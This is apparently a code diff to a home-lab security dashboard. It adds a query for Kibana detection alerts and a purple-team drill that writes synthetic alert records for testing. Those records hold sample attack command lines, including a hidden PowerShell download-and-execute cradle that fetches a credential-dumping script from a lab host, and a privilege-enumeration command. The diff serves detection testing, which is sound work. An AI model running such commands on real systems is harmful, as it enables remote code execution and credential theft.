@@ -52,9 +52,9 @@ GOLDEN_BASELINES: Dict[str, Any] = {
     "llama3_2_3b_nominal_tok_s": 107.8,
     "qwen3_5_9b_min_tok_s": 10.0,
     "qwen3_5_9b_nominal_tok_s": 11.7,
-    "gpu_vram_total_mb": 12288.0,
+    "gpu_vram_total_mb": 8192.0,  # NVIDIA GTX 1070 8GB Physical VRAM
     "gpu_vram_warn_pct": 85.0,
-    "gpu_vram_auto_heal_pct": 90.0,
+    "gpu_vram_auto_heal_pct": 88.0,
     "proxmox_cpu_warn_pct": 75.0,
     "proxmox_ram_warn_pct": 85.0,
     "zfs_free_min_pct": 20.0,
@@ -771,9 +771,50 @@ class JarvisWorkspaceStateManager:
         pending_soar = [a for a in all_actions if a.get("status") == "pending_approval"]
         executed_soar = [a for a in all_actions if a.get("status") == "executed"]
 
-        # 3. Fetch Top External Attackers & CTI Indicators (Lens 2: Analyst Incident Workbench)
+        # 3. Fetch Top External Attackers, Kibana Detection Engine Alerts & CTI Indicators (Lens 2)
         top_attackers: List[Dict[str, Any]] = []
+        detection_alerts: List[Dict[str, Any]] = []
         total_24h_drops = 0
+        try:
+            sig_res = await client.search(
+                index=".alerts-security.alerts-*,logs-soar.detections-*,winlogbeat-*",
+                size=6,
+                sort=[{"@timestamp": {"order": "desc"}}],
+                query={
+                    "bool": {
+                        "must": [
+                            {"range": {"@timestamp": {"gte": "now-24h", "lte": "now"}}},
+                            {
+                                "bool": {
+                                    "should": [
+                                        {"term": {"event.kind": "signal"}},
+                                        {"term": {"event.dataset": "jarvis.purple_team_alert"}},
+                                    ],
+                                    "minimum_should_match": 1,
+                                }
+                            },
+                        ]
+                    }
+                },
+            )
+            for h in sig_res.get("hits", {}).get("hits", []):
+                src = h.get("_source", {})
+                rule_info = src.get("kibana", {}).get("alert", {}).get("rule", {}) or src.get("rule", {})
+                detection_alerts.append(
+                    {
+                        "alert_id": h.get("_id"),
+                        "timestamp": src.get("@timestamp"),
+                        "rule_name": rule_info.get("name") or src.get("message", "Kibana Detection Alert"),
+                        "severity": (rule_info.get("severity") or src.get("event", {}).get("severity_label") or "HIGH").upper(),
+                        "host": src.get("host", {}).get("name", "Workstation-01"),
+                        "process_name": src.get("process", {}).get("name", ""),
+                        "command_line": src.get("process", {}).get("command_line", ""),
+                        "mitre_tactic": rule_info.get("threat_tactic", "Execution"),
+                    }
+                )
+        except Exception:
+            pass
+
         try:
             u_res = await client.search(
                 index="logs-network.unifi-*",
@@ -918,8 +959,11 @@ class JarvisWorkspaceStateManager:
                 ),
             }
 
-        # Determine active P0/P1 count and recommended mode
-        p0_p1_count = sum(1 for a in pending_soar if str(a.get("severity", "")).upper() in {"CRITICAL", "HIGH"})
+        # Determine active P0/P1 count (Pending high/critical SOAR actions + active Kibana Detection Alerts)
+        p0_p1_count = (
+            sum(1 for a in pending_soar if str(a.get("severity", "")).upper() in {"CRITICAL", "HIGH"})
+            + len(detection_alerts)
+        )
         lens_rec = self.recommend_active_lens(
             p0_p1_count=p0_p1_count,
             pending_soar_count=len(pending_soar),
@@ -950,6 +994,7 @@ class JarvisWorkspaceStateManager:
             "incident": {
                 "total_drops_window": total_24h_drops,
                 "top_attackers": top_attackers[:6],
+                "detection_alerts": detection_alerts,
             },
             "engineering": {
                 "candidates_count": len(cand_files),
@@ -978,3 +1023,89 @@ class JarvisWorkspaceStateManager:
             pass
 
         return state_payload
+
+    async def run_purple_team_atomic_drill(
+        self,
+        technique_id: str = "T1003.001",
+        cleanup_previous: bool = False,
+    ) -> Dict[str, Any]:
+        """Safe Purple-Team / Atomic Red Team Verification Runner.
+
+        Injects a synthetic ECS endpoint detection signal into `logs-soar.detections-default`
+        (matching deployed rules such as Credential Dumping via Mimikatz/NinjaCopy or Hidden Conhost
+        Execution) or cleans up synthetic drill alerts so the operator can verify P0/P1 HUD alerting
+        and automatic Lens 2 (Tactical Hunt) morphing end-to-end.
+        """
+        client = self.es.get_client()
+        index_name = "logs-soar.detections-default"
+        if cleanup_previous:
+            try:
+                await client.delete_by_query(
+                    index=index_name,
+                    query={"term": {"event.dataset": "jarvis.purple_team_alert"}},
+                    refresh=True,
+                )
+            except Exception:
+                pass
+            self.set_mode_override(mode="auto")
+            return {
+                "status": "cleaned",
+                "index": index_name,
+                "message": "Cleared all synthetic Purple-Team drill alerts and restored P0/P1 HUD to 0.",
+            }
+
+        now_iso = datetime.now(timezone.utc).isoformat()
+        scenarios = {
+            "T1003.001": {
+                "rule_name": "[Atomic Red Team T1003.001] Credential Access via Mimikatz / Invoke-NinjaCopy",
+                "severity": "CRITICAL",
+                "tactic": "Credential Access (T1003.001)",
+                "process_name": "powershell.exe",
+                "command_line": "powershell.exe -NoP -NonI -W Hidden IEX (New-Object Net.WebClient).DownloadString('https://atomic.internal.lab/Invoke-NinjaCopy.ps1')",
+            },
+            "T1059.001": {
+                "rule_name": "[Atomic Red Team T1059.001] Execution via Hidden Shell Conhost",
+                "severity": "HIGH",
+                "tactic": "Execution (T1059.001)",
+                "process_name": "conhost.exe",
+                "command_line": "conhost.exe --headless cmd.exe /c whoami /priv",
+            },
+        }
+        scen = scenarios.get(technique_id.upper(), scenarios["T1003.001"])
+        doc_id = f"atomic-drill-{uuid.uuid4().hex[:8]}"
+        doc = {
+            "@timestamp": now_iso,
+            "event": {
+                "kind": "signal",
+                "category": ["intrusion_detection", "process"],
+                "type": ["info"],
+                "dataset": "jarvis.purple_team_alert",
+                "severity_label": scen["severity"],
+            },
+            "rule": {
+                "name": scen["rule_name"],
+                "severity": scen["severity"],
+                "threat_tactic": scen["tactic"],
+            },
+            "host": {"name": "Workstation-01", "ip": "10.0.0.15"},
+            "process": {
+                "name": scen["process_name"],
+                "command_line": scen["command_line"],
+            },
+            "message": scen["rule_name"],
+        }
+        try:
+            await client.index(index=index_name, id=doc_id, document=doc, refresh=True)
+        except Exception as e:
+            return {"status": "error", "error": str(e)}
+
+        # Clear manual override so auto-morphing immediately shifts Pane to Lens 2 (Incident)
+        self.set_mode_override(mode="auto")
+        return {
+            "status": "triggered",
+            "drill_id": doc_id,
+            "technique_id": technique_id,
+            "rule_name": scen["rule_name"],
+            "severity": scen["severity"],
+            "auto_morphed_to": "incident",
+        }
